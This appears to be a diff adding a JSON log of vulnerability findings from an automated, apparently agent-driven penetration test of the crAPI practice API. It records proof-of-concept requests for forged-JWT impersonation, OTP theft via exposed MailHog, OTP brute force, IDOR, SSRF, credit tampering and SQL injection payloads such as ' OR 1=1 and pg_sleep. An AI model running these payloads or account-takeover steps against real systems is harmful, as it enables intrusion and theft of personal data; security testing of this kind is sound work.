@@ -1,0 +1,218 @@
+[
+ {
+  "id": "101",
+  "vulnclass": "token handling / JWT signature not verified",
+  "severity": "high",
+  "status": "pending",
+  "summary": "GET /identity/api/v2/user/dashboard on http://HOST_GW:9809 accepts a forged JWT (sub=admin@example.com, freshly generated random RS256 signature) and returns 200 with admin PII, so the JWT signature is not verified — any account incl. admin can be impersonated.",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"Fresh token generated this run (python3): header {\\\"alg\\\":\\\"RS256\\\",\\\"typ\\\":\\\"JWT\\\"}, payload {\\\"sub\\\":\\\"admin@example.com\\\",\\\"iat\\\":1796759065,\\\"exp\\\":1796762665}, 48 random bytes as signature -> <JWT>\\ncurl -s http://HOST_GW:9809/identity/api/v2/user/dashboard -H \\\"Authorization: Bearer $TOK\\\" -> HTTP 200 {\\\"id\\\":5,\\\"name\\\":\\\"Admin\\\",\\\"email\\\":\\\"admin@example.com\\\",\\\"number\\\":\\\"9010203040\\\",...,\\\"role\\\":\\\"ROLE_ADMIN\\\"}.\"}",
+  "ts": "2026-12-08T19:44:36Z"
+ },
+ {
+  "id": "100",
+  "vulnclass": "authentication",
+  "severity": "high",
+  "status": "pending",
+  "summary": "Unauthenticated MailHog API on http://HOST_GW:9809 exposes plaintext password-reset OTPs, enabling full account takeover via forget-password -> read OTP -> check-otp (verified end-to-end for i97_1796759055@example.com).",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"Signup i97_1796759055@example.com -> 200. POST /identity/api/auth/forget-password {\\\"email\\\":\\\"i97_1796759055@example.com\\\"} -> 200 {\\\"message\\\":\\\"OTP Sent on the provided email, i97_1796759055@example.com\\\",\\\"status\\\":200}.\\nUnauthenticated: curl -s http://HOST_GW:9809/mailhog/api/v2/messages (no auth, no query) returned total=35 incl. OTP email raw body \\\"Your one time generated otp is: 0780\\\".\\nPOST /identity/api/auth/v3/check-otp {\\\"email\\\":\\\"i97_1796759055@example.com\\\",\\\"otp\\\":\\\"0780\\\",\\\"password\\\":\\\"Passw0rd!777\\\"} -> HTTP 200 {\\\"message\\\":\\\"OTP verified\\\",\\\"status\\\":200}. Measured impact: attacker obtains victim OTP from unauthenticated MailHog and completes reset -> full ATO.\"}",
+  "ts": "2026-12-08T19:44:36Z"
+ },
+ {
+  "id": "93",
+  "vulnclass": "broken token handling (JWT signature not verified)",
+  "severity": "high",
+  "status": "pending",
+  "summary": "GET /identity/api/v2/user/dashboard accepts a forged JWT: a token with arbitrary sub=admin@example.com and garbage signature returns HTTP 200 with admin PII (number 9010203040, video), so any account incl. admin can be impersonated without the signing key.",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"GET /identity/api/v2/user/dashboard -H 'Authorization: Bearer <JWT>' -> HTTP 200 {\\\"id\\\":5,\\\"name\\\":\\\"Admin\\\",\\\"email\\\":\\\"admin@example.com\\\",\\\"number\\\":\\\"9010203040\\\",\\\"video_url\\\":\\\"data:image/jpeg;base64,B7HoBfK09fDx0A==\\\",\\\"video_name\\\":\\\"Admin_video\\\",\\\"available_credit\\\":100.0,\\\"video_id\\\":5,\\\"role\\\":\\\"ROLE_ADMIN\\\"}\"}",
+  "ts": "2026-12-08T19:42:52Z"
+ },
+ {
+  "id": "92",
+  "vulnclass": "sensitive data exposure",
+  "severity": "medium",
+  "status": "pending",
+  "summary": "GET /identity/api/v2/user/dashboard over-exposes PII for a legitimate token: response includes phone number, email, name, available_credit and video fields in one payload (id=22 i87user: number 9876500087, email, available_credit 100.0).",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"POST /identity/api/auth/login {email:i87_1796761000@example.com,password:Passw0rd!456} -> 200 Bearer token\\nGET /identity/api/v2/user/dashboard -H 'Authorization: Bearer <token>' -> {\\\"id\\\":22,\\\"name\\\":\\\"i87user\\\",\\\"email\\\":\\\"i87_1796761000@example.com\\\",\\\"number\\\":\\\"9876500087\\\",\\\"picture_url\\\":null,\\\"video_url\\\":null,\\\"video_name\\\":null,\\\"available_credit\\\":100.0,\\\"video_id\\\":0,\\\"role\\\":\\\"ROLE_USER\\\"}\"}",
+  "ts": "2026-12-08T19:42:52Z"
+ },
+ {
+  "id": "91",
+  "vulnclass": "authentication",
+  "severity": "high",
+  "status": "pending",
+  "summary": "Unauthenticated MailHog API exposes plaintext password-reset OTPs, enabling full account takeover via forget-password -> read OTP -> check-otp. Verified end-to-end for i87_1796761000@example.com: forget-password sent OTP, GET /mailhog/api/v2/messages?limit=1 returned \"Your one time generated otp is: 4390\" with no auth, and POST /identity/api/auth/v3/check-otp with that OTP returned 200 {\"message\":\"OTP verified\"}.",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"POST /identity/api/auth/forget-password {\\\"email\\\":\\\"i87_1796761000@example.com\\\"} -> {\\\"message\\\":\\\"OTP Sent on the provided email, i87_1796761000@example.com\\\",\\\"status\\\":200}\\nGET /mailhog/api/v2/messages?limit=1 -> body contains \\\"Subject: crAPI OTP\\\" and \\\"Your one time generated otp is: 4390\\\"\\nPOST /identity/api/auth/v3/check-otp {\\\"email\\\":\\\"i87_1796761000@example.com\\\",\\\"otp\\\":\\\"4390\\\",\\\"password\\\":\\\"Passw0rd!456\\\"} -> HTTP 200 {\\\"message\\\":\\\"OTP verified\\\",\\\"status\\\":200}\"}",
+  "ts": "2026-12-08T19:42:50Z"
+ },
+ {
+  "id": "81",
+  "vulnclass": "Sensitive data exposure (over-exposed PII in dashboard)",
+  "severity": "high",
+  "status": "pending",
+  "summary": "GET http://HOST_GW:9809/identity/api/v2/user/dashboard over-exposes PII in a single response: phone number, email, name, available_credit and a base64-encoded video/image blob (video_url) are returned for the authenticated account, and combined with the endpoint's acceptance of forged tokens lets an attacker who knows a victim's email dump that victim's phone, credit and video data.",
+  "evidence": "{\"by\": \"planner\", \"poc\": \"Legit account dashboard (GET /identity/api/v2/user/dashboard, Authorization: Bearer <tok207 token>):\\nHTTP/1.1 200 OK\\n{\\\"id\\\":8,\\\"name\\\":\\\"tester\\\",\\\"email\\\":\\\"tok207@example.com\\\",\\\"number\\\":\\\"1234567890\\\",\\\"picture_url\\\":null,\\\"video_url\\\":null,\\\"video_name\\\":null,\\\"available_credit\\\":90.0,\\\"video_id\\\":0,\\\"role\\\":\\\"ROLE_USER\\\"}\\n\\nSame endpoint with forged admin token returns: {\\\"id\\\":5,\\\"name\\\":\\\"Admin\\\",\\\"email\\\":\\\"admin@example.com\\\",\\\"number\\\":\\\"9010203040\\\",\\\"video_url\\\":\\\"data:image/jpeg;base64,B7HoBfK09fDx0A==\\\",\\\"video_name\\\":\\\"Admin_video\\\",\\\"available_credit\\\":100.0,\\\"video_id\\\":5,\\\"role\\\":\\\"ROLE_ADMIN\\\"}\\n\\nSensitive fields exposed: phone `number`, email, name, credit balance, video blob.\"}",
+  "ts": "2026-12-08T19:39:36Z"
+ },
+ {
+  "id": "80",
+  "vulnclass": "JWT signature not verified / authentication bypass",
+  "severity": "high",
+  "status": "pending",
+  "summary": "GET http://HOST_GW:9809/identity/api/v2/user/dashboard accepts a forged JWT: a token with arbitrary \"sub\" (admin@example.com) and a garbage HS256 signature was returned with HTTP 200 carrying the admin's PII (number 9010203040, video blob, ROLE_ADMIN) — the signature is not verified, so any account (incl. admin) can be impersonated without the signing key.",
+  "evidence": "{\"by\": \"planner\", \"poc\": \"Forged token (header {\\\"alg\\\":\\\"HS256\\\",\\\"typ\\\":\\\"JWT\\\"}, payload {\\\"sub\\\":\\\"admin@example.com\\\",\\\"iat\\\":...,\\\"exp\\\":...}, sig \\\"Zm9yZ2VkU2lnbmF0dXJl\\\" = base64 \\\"garbageSignature\\\"):\\nGET /identity/api/v2/user/dashboard  Authorization: Bearer <JWT>\\nHTTP/1.1 200 OK\\nContent-Type: a8f4b8d8-dfbb-4f3a-a2cd-a4a8a9bcdb2c\\n\\n{\\\"id\\\":5,\\\"name\\\":\\\"Admin\\\",\\\"email\\\":\\\"admin@example.com\\\",\\\"number\\\":\\\"9010203040\\\",\\\"picture_url\\\":null,\\\"video_url\\\":\\\"data:image/jpeg;base64,B7HoBfK09fDx0A==\\\",\\\"video_name\\\":\\\"Admin_video\\\",\\\"available_credit\\\":100.0,\\\"video_id\\\":5,\\\"role\\\":\\\"ROLE_ADMIN\\\"}\\n\\nControl (legit token for tok207@example.com): HTTP/1.1 200 OK {\\\"id\\\":8,\\\"name\\\":\\\"tester\\\",\\\"email\\\":\\\"tok207@example.com\\\",\\\"number\\\":\\\"1234567890\\\",...,\\\"role\\\":\\\"ROLE_USER\\\"}\"}",
+  "ts": "2026-12-08T19:39:27Z"
+ },
+ {
+  "id": "79",
+  "vulnclass": "Broken Authentication (no OTP attempt limit)",
+  "severity": "medium",
+  "status": "pending",
+  "summary": "POST http://HOST_GW:9809/identity/api/auth/v3/check-otp enforces no attempt limit on the 4-digit password-reset OTP: after issuing OTP 4079, six consecutive wrong guesses each returned 500 \"Invalid OTP! Please try again..\", and the correct OTP still verified (HTTP 200 {\"message\":\"OTP verified\"}), so the code can be brute-forced (10k space) within the reset window.",
+  "evidence": "{\"by\": \"planner\", \"poc\": \"POST /identity/api/auth/forget-password {\\\"email\\\":\\\"tok207@example.com\\\"} -> 200 {\\\"message\\\":\\\"OTP Sent on the provided email, tok207@example.com\\\",\\\"status\\\":200}  (OTP=4079)\\n\\nPOST /identity/api/auth/v3/check-otp {\\\"email\\\":\\\"tok207@example.com\\\",\\\"otp\\\":\\\"1111\\\",\\\"password\\\":\\\"...\\\"} -> 500 {\\\"message\\\":\\\"Invalid OTP! Please try again..\\\",\\\"status\\\":500}\\n... same for 2222,3333,4444,5555,6666 (6 wrong attempts, all 500, no lockout)\\n\\nPOST /identity/api/auth/v3/check-otp {\\\"email\\\":\\\"tok207@example.com\\\",\\\"otp\\\":\\\"4079\\\",\\\"password\\\":\\\"...\\\"} -> HTTP/1.1 200 OK {\\\"message\\\":\\\"OTP verified\\\",\\\"status\\\":200}\\n\\nAlso verified with OTP 5774: correct OTP after 6 wrong guesses passed the OTP check (failed only later on missing password: \\\"rawPassword cannot be null\\\"), showing the OTP check itself succeeded despite 6 prior failures.\"}",
+  "ts": "2026-12-08T19:39:15Z"
+ },
+ {
+  "id": "78",
+  "vulnclass": "Sensitive data exposure (MailHog publicly exposed)",
+  "severity": "high",
+  "status": "pending",
+  "summary": "Unauthenticated GET http://HOST_GW:9809/mailhog/api/v2/messages exposes every outgoing crAPI email, including plaintext password-reset OTPs, so anyone can read a victim's OTP and complete a password reset (account takeover). Live-verified in intent 76: the API returned HTTP 200 with total=22 messages including \"Your one time generated otp is: 7991\"; a fresh POST /identity/api/auth/forget-password for tok207@example.com was immediately followed by retrieving the new OTP \"5774\" in plaintext from MailHog, with no authentication required.",
+  "evidence": "{\"by\": \"planner\", \"poc\": \"Request: curl -s -i http://HOST_GW:9809/mailhog/api/v2/messages\\nResponse: HTTP/1.1 200 OK, Server: openresty/1.27.1.2, Content-Type: text/json, Content-Length: 59623\\n{\\\"total\\\":22,\\\"count\\\":22,\\\"start\\\":0,\\\"items\\\":[ ... {\\\"To\\\":[{\\\"Mailbox\\\":\\\"tok207\\\",\\\"Domain\\\":\\\"example.com\\\"}],\\\"Subject\\\":[\\\"crAPI OTP\\\"], ... \\\"Your one time generated otp is: 7991\\\" ... ]}\\n\\nFresh OTP disclosure (unauthenticated):\\nPOST /identity/api/auth/forget-password {\\\"email\\\":\\\"tok207@example.com\\\"}\\n -> HTTP/1.1 200 OK  {\\\"message\\\":\\\"OTP Sent on the provided email, tok207@example.com\\\",\\\"status\\\":200}\\nGET /mailhog/api/v2/messages (latest for tok207) ->\\n  Subject: crAPI OTP ... \\\"Your one time generated otp is: 5774\\\"\\n\\n(Second run showed OTP 4079 retrievable the same way.) No cookies/Authorization sent to /mailhog/.\"}",
+  "ts": "2026-12-08T19:39:10Z"
+ },
+ {
+  "id": "56",
+  "vulnclass": "broken access control / IDOR (BOLA)",
+  "severity": "high",
+  "status": "pending",
+  "summary": "Read-side IDOR/BOLA across four crAPI surfaces: GET /workshop/api/shop/orders/{id} leaks other users' PII + masked card data; GET /identity/api/v2/vehicle/{carId}/location leaks other users' name/email/GPS; GET /workshop/api/mechanic/service_request/{id} and GET /workshop/api/merchant/service_requests/{VIN} leak owner VIN/email/phone/problem details — all readable by any authenticated attacker with a low-privilege account.",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"Auth: POST /identity/api/auth/login with {email:\\\"tok207@example.com\\\",password:\\\"Passw0rd!\\\"} -> HTTP 200, RS256 token.\\n\\n1) ORDER (cross-tenant both directions, byte-identical):\\n$ curl -s -i 'http://HOST_GW:9809/workshop/api/shop/orders/6' -H 'Authorization: Bearer <tok207>'\\nHTTP/1.1 200 OK\\n{\\\"order\\\":{\\\"id\\\":6,\\\"user\\\":{\\\"email\\\":\\\"idor208@example.com\\\",\\\"number\\\":\\\"9876543211\\\"},\\\"product\\\":{\\\"id\\\":2,\\\"name\\\":\\\"Wheel\\\",\\\"price\\\":\\\"10.00\\\"},\\\"quantity\\\":1,\\\"status\\\":\\\"delivered\\\",\\\"transaction_id\\\":\\\"2882c962-94a8-42a7-b2b4-eba5816f4715\\\"},\\\"payment\\\":{\\\"card_number\\\":\\\"XXXXXXXXXXXX2379\\\",\\\"card_owner_name\\\":\\\"vic\\\",\\\"card_type\\\":\\\"Visa\\\",\\\"card_expiry\\\":\\\"10/2030\\\"}}\\n\\n$ curl -s -i 'http://HOST_GW:9809/workshop/api/shop/orders/7' -H 'Authorization: Bearer <idor208>'\\nHTTP/1.1 200 OK\\n{\\\"order\\\":{\\\"id\\\":7,\\\"user\\\":{\\\"email\\\":\\\"tok207@example.com\\\",\\\"number\\\":\\\"1234567890\\\"}},\\\"payment\\\":{\\\"card_number\\\":\\\"XXXXXXXXXXXX3784\\\",\\\"card_owner_name\\\":\\\"tester\\\",\\\"card_type\\\":\\\"MasterCard\\\",\\\"card_expiry\\\":\\\"02/2028\\\"}}\\n\\n2) VEHICLE LOCATION (UUIDs from GET /community/api/v2/community/posts/recent):\\n$ curl -s -i 'http://HOST_GW:9809/identity/api/v2/vehicle/f89b5f21-7829-45cb-a650-299a61090378/location' -H 'Authorization: Bearer <tok207>'\\nHTTP/1.1 200 OK\\n{\\\"carId\\\":\\\"f89b5f21-7829-45cb-a650-299a61090378\\\",\\\"vehicleLocation\\\":{\\\"id\\\":1,\\\"latitude\\\":\\\"32.778889\\\",\\\"longitude\\\":\\\"-91.919243\\\"},\\\"fullName\\\":\\\"Adam\\\",\\\"email\\\":\\\"adam007@example.com\\\"}\\n(same for 4bae9968-ec7f-4de3-a3a0-ba1b2ab5e5e5 -> Robot 37.746880,-84.301460, robot001@example.com)\\n\\n3) MECHANIC SERVICE_REQUEST:\\n$ curl -s -i 'http://HOST_GW:9809/workshop/api/mechanic/service_request/2' -H 'Authorization: Bearer <tok207>'\\nHTTP/1.1 200 OK\\n{\\\"id\\\":2,\\\"vehicle\\\":{\\\"id\\\":1,\\\"vin\\\":\\\"7ECOX34KJTV359804\\\",\\\"owner\\\":{\\\"email\\\":\\\"adam007@example.com\\\",\\\"number\\\":\\\"9876895423\\\"}},\\\"problem_details\\\":\\\"...call on my mobile 9876895423,...\\\",\\\"status\\\":\\\"pending\\\"}\\n\\n4) MERCHANT SERVICE_REQUESTS BY VIN:\\n$ curl -s -i 'http://HOST_GW:9809/workshop/api/merchant/service_requests/8VAUI03PRUQ686911' -H 'Authorization: Bearer <tok207>'\\nHTTP/1.1 200 OK\\n{\\\"service_requests\\\":[{\\\"id\\\":3,\\\"vehicle\\\":{\\\"vin\\\":\\\"8VAUI03PRUQ686911\\\",\\\"owner\\\":{\\\"email\\\":\\\"pogba006@example.com\\\",\\\"number\\\":\\\"9876570006\\\"}},\\\"problem_details\\\":\\\"... mobile 9876570006 ...\\\"}],\\\"count\\\":2}\\n\\nRaw full headers+body for every call saved to /app/data/tasks/1/i51/{order,vehicle,mechanic,control}.txt.\"}",
+  "ts": "2026-12-08T19:32:14Z"
+ },
+ {
+  "id": "50",
+  "vulnclass": "SSRF",
+  "severity": "medium",
+  "status": "pending",
+  "summary": "Server-Side Request Forgery in POST /workshop/api/merchant/contact_mechanic: the server fetches the attacker-supplied mechanic_api URL and reflects the fetched HTTP status code and full response body back to the caller.",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"Authenticated attacker (any registered user, e.g. atk9_1796756660@example.com) issues:\\nPOST /workshop/api/merchant/contact_mechanic HTTP/1.1\\nAuthorization: Bearer <JWT>\\nContent-Type: application/json\\n\\n{\\\"mechanic_api\\\":\\\"http://HOST_GW:9809/community/api/v2/community/posts/recent\\\",\\\"receiver_email\\\":\\\"x@x.com\\\",\\\"repeat_request_if_failed\\\":false,\\\"number_of_repeats\\\":1,\\\"problem_details\\\":\\\"test\\\"}\\n\\nResponse (HTTP 200): {\\\"response_from_mechanic_api\\\":{\\\"posts\\\":[{\\\"id\\\":\\\"YDW47f26yHiYDtAPX6H3Z8\\\",...,\\\"author\\\":{\\\"nickname\\\":\\\"macoup\\\",\\\"email\\\":\\\"ma_coup1796758072@example.com\\\",...}} ...]}}\\n\\nAdditional live proof — the server-side GET is issued to whatever URL is supplied and the status/body are reflected back verbatim:\\n- mechanic_api=http://HOST_GW:9809/workshop/api/shop/products -> HTTP 200, body reflected: {\\\"response_from_mechanic_api\\\":{\\\"products\\\":[{\\\"id\\\":2,\\\"name\\\":\\\"Wheel\\\",\\\"price\\\":\\\"10.00\\\"...},{\\\"id\\\":1,\\\"name\\\":\\\"Seat\\\"...}],\\\"credit\\\":190.0,\\\"count\\\":2},\\\"status\\\":200}\\n- mechanic_api=http://HOST_GW:9809/nonexistent-xyz -> HTTP 404, reflected body: \\\"<html>\\\\r\\\\n<head><title>404 Not Found</title></head>...<center>openresty/1.27.1.2</center>...</html>\\\", status:404\\n- mechanic_api=http://HOST_GW:9809/identity/api/auth/login -> \\\"status\\\":405,\\\"title\\\":\\\"Method Not Allowed\\\",\\\"detail\\\":\\\"Method 'GET' is not supported.\\\",\\\"instance\\\":\\\"/identity/api/auth/login\\\"  (proves the fetch is a server-side HTTP GET\\n- scheme case-insensitive: HTTP://HOST_GW:9809/... also worked. file:///etc/passwd -> 500 Server Error.\\n\\nCounterevidence / limits seen: loopback targets (http://127.0.0.1:8080, :8081, :9090, :9809, :1, /) all returned {\\\"message\\\":\\\"Could not connect to mechanic api.\\\"} (HTTP 400), i.e. the workshop service could not reach 127.0.0.1 loopback from its network namespace, and https:// to HOST_GW:9809 failed — so no loopback-only service was reachable in this deployment. The confirmed impact is arbitrary server-side HTTP GET requests with full status/body reflection (capability to fetch and read any host reachable from the server; here the internal backends were reachable only via the public IP).\"}",
+  "ts": "2026-12-08T19:30:19Z"
+ },
+ {
+  "id": "47",
+  "vulnclass": "Mass Assignment / Client-Controlled Value (business logic)",
+  "severity": "medium",
+  "status": "pending",
+  "summary": "POST /workshop/api/shop/apply_coupon trusts the client-supplied `amount` field as the credit value to add: any authenticated user can claim coupon TRAC075 (real value $75) with an arbitrary `amount` and receive that exact amount credited to `available_credit`. A fresh account's balance jumps from 100.0 to 5100.0 when amount=5000 is sent, i.e. the user controls how much store credit they receive.",
+  "evidence": "{\"by\": \"work#3\", \"poc\": \"Attacker account ma_final1796758125@example.com (id 17), baseline:\\nGET /identity/api/v2/user/dashboard -> {\\\"id\\\":17,...,\\\"available_credit\\\":100.0,...,\\\"role\\\":\\\"ROLE_USER\\\"}\\nPOST /workshop/api/shop/apply_coupon  body {\\\"coupon_code\\\":\\\"TRAC075\\\",\\\"amount\\\":5000}\\n -> HTTP 200 {\\\"credit\\\":5100.0,\\\"message\\\":\\\"Coupon successfully applied!\\\"}\\nGET /identity/api/v2/user/dashboard -> {\\\"id\\\":17,...,\\\"available_credit\\\":5100.0,...,\\\"role\\\":\\\"ROLE_USER\\\"}\\n\\nVerbatim tool output (final_proof.sh):\\n### 1. Baseline dashboard\\n{\\\"id\\\":17,\\\"name\\\":\\\"mafinal\\\",\\\"email\\\":\\\"ma_final1796758125@example.com\\\",\\\"number\\\":\\\"1796758125\\\",\\\"picture_url\\\":null,\\\"video_url\\\":null,\\\"video_name\\\":null,\\\"available_credit\\\":100.0,\\\"video_id\\\":0,\\\"role\\\":\\\"ROLE_USER\\\"}\\n### 2. POST apply_coupon with client-supplied amount=5000 (coupon TRAC075 real value is 75)\\n{\\\"credit\\\":5100.0,\\\"message\\\":\\\"Coupon successfully applied!\\\"}\\nHTTP 200\\n### 3. Dashboard after — available_credit now 100+5000=5100\\n{\\\"id\\\":17,...,\\\"available_credit\\\":5100.0,...,\\\"role\\\":\\\"ROLE_USER\\\"}\\n\\nEarlier independent run on account ma_coup...: apply coupon amount=100 -> {\\\"credit\\\":190.0,...} from baseline 90.0 (increment 100 = sent amount, not coupon face value 75).\"}",
+  "ts": "2026-12-08T19:28:59Z"
+ },
+ {
+  "id": "44",
+  "vulnclass": "SQL Injection",
+  "severity": "high",
+  "status": "pending",
+  "summary": "SQL injection in the `coupon_code` parameter of POST /workshop/api/shop/apply_coupon. The coupon code is concatenated into a PostgreSQL query without parameterization. An authenticated attacker can inject boolean conditions that change the coupon-lookup result (differential response) and execute time-based payloads: a `pg_sleep(N)` subquery delays the response by N seconds, proving blind/time-based SQLi against a PostgreSQL backend.",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"Account inj20_1796757911@example.com (Bearer token). Endpoint POST http://HOST_GW:9809/workshop/api/shop/apply_coupon body {\\\"coupon_code\\\":PAYLOAD,\\\"amount\\\":100}.\\n\\n1) Baseline unknown coupon code:\\n{\\\"coupon_code\\\":\\\"NOPE\\\",\\\"amount\\\":100} -> 400 {\\\"message\\\":\\\"Coupon not found\\\"} time=0.0268s\\n\\n2) Boolean TRUE injection matches a coupon:\\n{\\\"coupon_code\\\":\\\"' OR 1=1-- -\\\",\\\"amount\\\":100} -> 400 {\\\"message\\\":\\\"TRAC075 Coupon code is already claimed by you!! Please try with another coupon code\\\"}\\n{\\\"coupon_code\\\":\\\"' OR 1=2-- -\\\",\\\"amount\\\":100} -> 400 {\\\"message\\\":\\\"Coupon not found\\\"}   (differential TRUE vs FALSE)\\n\\n3) Time-based, PostgreSQL pg_sleep:\\n{\\\"coupon_code\\\":\\\"x';SELECT pg_sleep(3)-- -\\\",\\\"amount\\\":100} -> 400 time=3.031078s\\n{\\\"coupon_code\\\":\\\"x';SELECT pg_sleep(3)-- -\\\",\\\"amount\\\":100} (repeat) -> 400 time=3.026675s\\n{\\\"coupon_code\\\":\\\"x' AND 1=(SELECT 1 FROM pg_sleep(3))-- -\\\",\\\"amount\\\":100} -> 400 time=3.033819s\\n{\\\"coupon_code\\\":\\\"x';SELECT pg_sleep(4)-- -\\\",\\\"amount\\\":100} -> 400 time=4.029760s\\nControl {\\\"coupon_code\\\":\\\"NOPE\\\"} -> time=0.026797s (no delay).\\n\\nThe 3-4s sleeps reproduce exactly with the injected statement and the plain-unknown-code control returns in ~27ms, confirming the delay is server-side query execution (time-based blind SQLi) on a PostgreSQL backend.\"}",
+  "ts": "2026-12-08T19:25:47Z"
+ },
+ {
+  "id": "41",
+  "vulnclass": "Information disclosure",
+  "severity": "low",
+  "status": "pending",
+  "summary": "Verbose error handling leaks internals: POST /identity/api/v2/user/reset-password with an empty body returns HTTP 500 with raw text 'rawPassword cannot be null' (unhandled Java exception), and signup/login validation errors expose Spring internal class names (signUpForm, org.springframework...BeanPropertyBindingResult). Additionally the openresty front leaks the internal host: bare GET /identity, /community, /workshop return 301 Location: http://127.0.0.1/<prefix>/.",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"POST /identity/api/v2/user/reset-password {} -> HTTP/1.1 500 Internal Server Error, Content-Type: text/plain;charset=UTF-8, body: rawPassword cannot be null\\n\\nPOST /identity/api/auth/signup {} -> 400 body includes: {\\\"message\\\":\\\"Validation failed\\\",\\\"details\\\":\\\"org.springframework.validation.BeanPropertyBindingResult: 4 errors\\\\nField error in object 'signUpForm' on field 'name': ...\\\"}\\n\\nGET /identity -> HTTP/1.1 301 Moved Permanently, Location: http://127.0.0.1/identity/\\nGET /community -> Location: http://127.0.0.1/community/\\nGET /workshop -> Location: http://127.0.0.1/workshop/\\n3 of 3 prefixes leaked internal host 127.0.0.1 in Location.\"}",
+  "ts": "2026-12-08T19:23:53Z"
+ },
+ {
+  "id": "40",
+  "vulnclass": "Sensitive data exposure",
+  "severity": "medium",
+  "status": "pending",
+  "summary": "Workshop mechanic reports are enumerable and leak owners' PII: GET /workshop/api/mechanic/mechanic_report?report_id=N (and /service_request/N, /merchant/service_requests/<VIN>) return the vehicle VIN, the owner's email and phone number, and free-text problem details (which repeat phone/email) for ANY report id, regardless of who is authenticated.",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"GET /workshop/api/mechanic/mechanic_report?report_id=1 ->\\n{\\\"id\\\":1,\\\"mechanic\\\":{\\\"id\\\":2,\\\"mechanic_code\\\":\\\"TRAC_JME\\\",\\\"user\\\":{\\\"email\\\":\\\"james@example.com\\\",\\\"number\\\":\\\"\\\"}},\\\"vehicle\\\":{\\\"id\\\":2,\\\"vin\\\":\\\"8VAUI03PRUQ686911\\\",\\\"owner\\\":{\\\"email\\\":\\\"pogba006@example.com\\\",\\\"number\\\":\\\"9876570006\\\"}},\\\"problem_details\\\":\\\"My car MG Motor - Hector Plus is having issues.\\\\nCan you give me a call on my mobile 9876570006,\\\\nOr send me an email at pogba006@example.com\\\\nThanks,\\\\nPogba.\\\\n\\\",\\\"status\\\":\\\"cancelled\\\",...}\\n\\nreport_id=2 -> Adam: vin 7ECOX34KJTV359804, owner adam007@example.com/9876895423.\\n2 of 2 report ids returned another user's VIN + email + phone + problem details.\"}",
+  "ts": "2026-12-08T19:23:49Z"
+ },
+ {
+  "id": "39",
+  "vulnclass": "Sensitive data exposure",
+  "severity": "high",
+  "status": "pending",
+  "summary": "GET /identity/api/v2/vehicle/<carId>/location returns other users' real-time GPS coordinates together with their full name and email. An authenticated attacker who knows/guesses a vehicle UUID (leaked in community posts) obtains that user's exact latitude/longitude and identity, enabling physical tracking.",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"GET /identity/api/v2/vehicle/f89b5f21-7829-45cb-a650-299a61090378/location with attacker token ->\\n{\\\"carId\\\":\\\"f89b5f21-7829-45cb-a650-299a61090378\\\",\\\"vehicleLocation\\\":{\\\"id\\\":1,\\\"latitude\\\":\\\"32.778889\\\",\\\"longitude\\\":\\\"-91.919243\\\"},\\\"fullName\\\":\\\"Adam\\\",\\\"email\\\":\\\"adam007@example.com\\\"}\\n\\nOther vehicles similarly:\\n- 4bae9968-ec7f-4de3-a3a0-ba1b2ab5e5e5 -> 37.746880/-84.301460, \\\"Robot\\\", robot001@example.com\\n- cd515c12-0fc1-48ae-8b61-9230b70a845b -> 31.284788/-92.471176, \\\"Pogba\\\", pogba006@example.com\\n(3 of 3 non-owned vehicle UUIDs returned GPS + name + email; attacker's own account has 0 vehicles.)\"}",
+  "ts": "2026-12-08T19:23:49Z"
+ },
+ {
+  "id": "38",
+  "vulnclass": "Sensitive data exposure",
+  "severity": "high",
+  "status": "pending",
+  "summary": "crAPI's /identity/api/v2/user/dashboard over-exposes sensitive PII: it returns the account's phone number (`number`), email, name, credit balance and a base64-encoded video/image blob (`video_url`) in a single response. Combined with the dashboard's acceptance of forged tokens (signature not verified), any attacker who knows a victim's email can dump that user's phone, credit and video data. The endpoint exposes full PII for the seeded accounts (Adam/Pogba/Robot/Admin).",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"GET /identity/api/v2/user/dashboard (Authorization: Bearer <JWT>, own valid token atk9_1796756660@example.com) returns:\\n{\\\"id\\\":9,\\\"name\\\":\\\"Atk Nine\\\",\\\"email\\\":\\\"atk9_1796756660@example.com\\\",\\\"number\\\":\\\"bb5b9502eb\\\",\\\"picture_url\\\":null,\\\"video_url\\\":null,\\\"video_name\\\":null,\\\"available_credit\\\":100.0,\\\"video_id\\\":0,\\\"role\\\":\\\"ROLE_USER\\\"}\\n\\nSame endpoint with forged tokens (sub=seeded users) returns their PII:\\nAdam: {\\\"id\\\":1,\\\"name\\\":\\\"Adam\\\",\\\"email\\\":\\\"adam007@example.com\\\",\\\"number\\\":\\\"9876895423\\\",\\\"video_url\\\":\\\"data:image/jpeg;base64,OFHZ1HrLkz2+cA==\\\",\\\"available_credit\\\":100.0,\\\"video_name\\\":\\\"Adam_video\\\",\\\"role\\\":\\\"ROLE_PREDEFINE\\\"}\\nAdmin: {\\\"id\\\":5,\\\"name\\\":\\\"Admin\\\",\\\"email\\\":\\\"admin@example.com\\\",\\\"number\\\":\\\"9010203040\\\",\\\"video_url\\\":\\\"data:image/jpeg;base64,B7HoBfK09fDx0A==\\\",\\\"role\\\":\\\"ROLE_ADMIN\\\"}\\n\\nThe response leaks phone number (number), name, email, credit balance, and a base64 video/image blob. 4 of 4 seeded users returned full PII (Adam, Pogba, Robot, Admin).\"}",
+  "ts": "2026-12-08T19:23:45Z"
+ },
+ {
+  "id": "36",
+  "vulnclass": "User Enumeration",
+  "severity": "low",
+  "status": "pending",
+  "summary": "crAPI identity service leaks account existence via distinct responses on login and forget-password for registered vs unregistered emails.",
